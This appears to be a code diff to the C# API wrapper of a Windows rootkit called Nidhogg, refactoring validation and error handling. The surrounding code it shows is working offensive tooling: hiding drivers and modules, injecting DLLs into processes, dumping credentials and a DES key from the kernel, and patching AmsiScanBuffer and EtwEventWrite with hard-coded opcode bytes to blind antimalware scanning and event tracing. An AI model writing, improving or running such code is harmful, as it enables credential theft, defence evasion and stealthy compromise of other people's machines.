@@ -11,7 +11,7 @@ namespace NidhoggCSharpApi
     {
         private string ParsePath(string path)
         {
-            if (path.Length == 0)
+            if (string.IsNullOrEmpty(path))
                 return "";
 
             if (path.Contains("C:\\Windows"))
@@ -24,7 +24,7 @@ namespace NidhoggCSharpApi
 
         private NidhoggErrorCodes DriverHiding(string driverName, bool hide)
         {
-            if (driverName.Length == 0 || driverName.Length > MAX_PATH)
+            if (string.IsNullOrEmpty(driverName) || driverName.Length > MAX_PATH)
                 return NidhoggErrorCodes.NIDHOGG_INVALID_INPUT;
 
             HiddenDriverInformation inputHideDriver = new HiddenDriverInformation
@@ -48,7 +48,7 @@ namespace NidhoggCSharpApi
 
         public NidhoggErrorCodes DllInject(uint pid, string dllPath, InjectionType injectionType)
         {
-            if (pid == 0 || pid == SYSTEM_PID || dllPath.Length == 0 || dllPath.Length > MAX_PATH)
+            if (pid == 0 || pid == SYSTEM_PID || string.IsNullOrEmpty(dllPath) || dllPath.Length > MAX_PATH)
                 return NidhoggErrorCodes.NIDHOGG_INVALID_INPUT;
 
             DllInformation inputInjectDll = new DllInformation
@@ -83,7 +83,7 @@ namespace NidhoggCSharpApi
 
         public NidhoggErrorCodes HideModule(uint pid, string moduleName)
         {
-            if (pid == 0 || pid == SYSTEM_PID || moduleName.Length == 0 || moduleName.Length > MAX_PATH)
+            if (pid == 0 || pid == SYSTEM_PID || string.IsNullOrEmpty(moduleName) || moduleName.Length > MAX_PATH)
                 return NidhoggErrorCodes.NIDHOGG_INVALID_INPUT;
 
             HiddenModuleInformation inputHideModule = new HiddenModuleInformation
@@ -101,32 +101,31 @@ namespace NidhoggCSharpApi
             int i;
             bool success = true;
             OutputCredentials currentOutputCreds = new OutputCredentials();
-            uint credAmount = 0;
-            credAmount = NidhoggRecieveDataIoctl(credAmount, IOCTL_DUMP_CREDENTIALS);
-
-            if (credAmount == 0)
+            if (!TryNidhoggRecieveDataIoctl(0u, IOCTL_DUMP_CREDENTIALS, out uint credAmount) || credAmount == 0)
                 return (null, new DesKeyInformation());
 
             // Getting DES key.
             DesKeyInformation desKeyInformation = new DesKeyInformation();
-            desKeyInformation = NidhoggRecieveDataIoctl(desKeyInformation, IOCTL_DUMP_CREDENTIALS);
-
-            if (desKeyInformation.Size == 0)
-                throw new NidhoggApiException("[-] Failed to dump credentials: Invalid DES key size");
+            if (!TryNidhoggRecieveDataIoctl(desKeyInformation, IOCTL_DUMP_CREDENTIALS, out desKeyInformation) || desKeyInformation.Size == 0)
+            {
+                lastError = NidhoggErrorCodes.NIDHOGG_GENERAL_ERROR;
+                LastErrorMessage = "Failed to dump credentials: Invalid DES key size";
+                return (null, new DesKeyInformation());
+            }
 
             desKeyInformation.Data = Marshal.AllocHGlobal((int)desKeyInformation.Size);
 
             if (desKeyInformation.Data == IntPtr.Zero)
-                throw new NidhoggApiException("[-] Failed to dump credentials: Failed to allocate DES key memory");
-
-            try
             {
-                desKeyInformation = NidhoggSendRecieveDataIoctl(desKeyInformation, IOCTL_DUMP_CREDENTIALS);
+                lastError = NidhoggErrorCodes.NIDHOGG_GENERAL_ERROR;
+                LastErrorMessage = "Failed to dump credentials: Failed to allocate DES key memory";
+                return (null, new DesKeyInformation());
             }
-            catch (NidhoggApiException e)
+
+            if (!TryNidhoggSendRecieveDataIoctl(desKeyInformation, IOCTL_DUMP_CREDENTIALS, out desKeyInformation))
             {
                 Marshal.FreeHGlobal(desKeyInformation.Data);
-                throw e;
+                return (null, new DesKeyInformation());
             }
 
             Credentials[] credentials = new Credentials[credAmount];
@@ -140,9 +139,9 @@ namespace NidhoggCSharpApi
                 currentOutputCreds.Creds.Domain.Length = 0;
                 currentOutputCreds.Creds.EncryptedHash.Buffer = IntPtr.Zero;
                 currentOutputCreds.Creds.EncryptedHash.Length = 0;
-                currentOutputCreds = NidhoggSendRecieveDataIoctl(currentOutputCreds, IOCTL_DUMP_CREDENTIALS);
 
-                if (currentOutputCreds.Creds.Username.Length == 0)
+                if (!TryNidhoggSendRecieveDataIoctl(currentOutputCreds, IOCTL_DUMP_CREDENTIALS, out currentOutputCreds) ||
+                    currentOutputCreds.Creds.Username.Length == 0)
                 {
                     success = false;
                     break;
@@ -190,7 +189,14 @@ namespace NidhoggCSharpApi
                     break;
                 }
 
-                currentOutputCreds = NidhoggSendRecieveDataIoctl(currentOutputCreds, IOCTL_DUMP_CREDENTIALS);
+                if (!TryNidhoggSendRecieveDataIoctl(currentOutputCreds, IOCTL_DUMP_CREDENTIALS, out currentOutputCreds))
+                {
+                    Marshal.FreeHGlobal(currentOutputCreds.Creds.EncryptedHash.Buffer);
+                    Marshal.FreeHGlobal(currentOutputCreds.Creds.Domain.Buffer);
+                    Marshal.FreeHGlobal(currentOutputCreds.Creds.Username.Buffer);
+                    success = false;
+                    break;
+                }
 
                 credentials[i] = new Credentials
                 {
@@ -217,7 +223,9 @@ namespace NidhoggCSharpApi
                         Marshal.FreeHGlobal(credentials[j].EncryptedHash.Buffer);
                 }
 
-                throw new NidhoggApiException("[-] Failed to dump credentials");
+                lastError = NidhoggErrorCodes.NIDHOGG_GENERAL_ERROR;
+                LastErrorMessage = "Failed to dump credentials";
+                return (null, new DesKeyInformation());
             }
 
             return (credentials, desKeyInformation);
@@ -225,8 +233,8 @@ namespace NidhoggCSharpApi
 
         public NidhoggErrorCodes PatchModule(uint pid, IntPtr patch, uint patchLength, string functionName, string moduleName)
         {
-            if (pid == 0 || pid == SYSTEM_PID || moduleName.Length == 0 || moduleName.Length > MAX_PATH ||
-                functionName.Length == 0 || patchLength == 0 || patch == IntPtr.Zero)
+            if (pid == 0 || pid == SYSTEM_PID || string.IsNullOrEmpty(moduleName) || moduleName.Length > MAX_PATH ||
+                string.IsNullOrEmpty(functionName) || patchLength == 0 || patch == IntPtr.Zero)
                 return NidhoggErrorCodes.NIDHOGG_INVALID_INPUT;
 
             PatchedModule inputPatchModule = new PatchedModule
@@ -245,24 +253,38 @@ namespace NidhoggCSharpApi
         {
             byte[] patch = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 };
             IntPtr patchPtr = Marshal.AllocHGlobal(patch.Length);
-            Marshal.Copy(patch, 0, patchPtr, patch.Length);
-
-            NidhoggErrorCodes error = PatchModule(pid, patchPtr, (uint)patch.Length, "AmsiScanBuffer",
-                "C:\\Windows\\System32\\Amsi.dll");
-            Marshal.FreeHGlobal(patchPtr);
-            return error;
+            try
+            {
+                Marshal.Copy(patch, 0, patchPtr, patch.Length);
+                return PatchModule(pid, patchPtr, (uint)patch.Length, "AmsiScanBuffer",
+                    "C:\\Windows\\System32\\Amsi.dll");
+            }
+            finally
+            {
+                if (patchPtr != IntPtr.Zero)
+                {
+                    Marshal.FreeHGlobal(patchPtr);
+                }
+            }
         }
 
         public NidhoggErrorCodes EtwPatch(uint pid)
         {
             byte[] patch = { 0xC3 };
             IntPtr patchPtr = Marshal.AllocHGlobal(patch.Length);
-            Marshal.Copy(patch, 0, patchPtr, patch.Length);
-
-            NidhoggErrorCodes error = PatchModule(pid, patchPtr, (uint)patch.Length, "EtwEventWrite",
-                               "C:\\Windows\\System32\\ntdll.dll");
-            Marshal.FreeHGlobal(patchPtr);
-            return error;
+            try
+            {
+                Marshal.Copy(patch, 0, patchPtr, patch.Length);
+                return PatchModule(pid, patchPtr, (uint)patch.Length, "EtwEventWrite",
+                    "C:\\Windows\\System32\\ntdll.dll");
+            }
+            finally
+            {
+                if (patchPtr != IntPtr.Zero)
+                {
+                    Marshal.FreeHGlobal(patchPtr);
+                }
+            }
         }
     }
 }
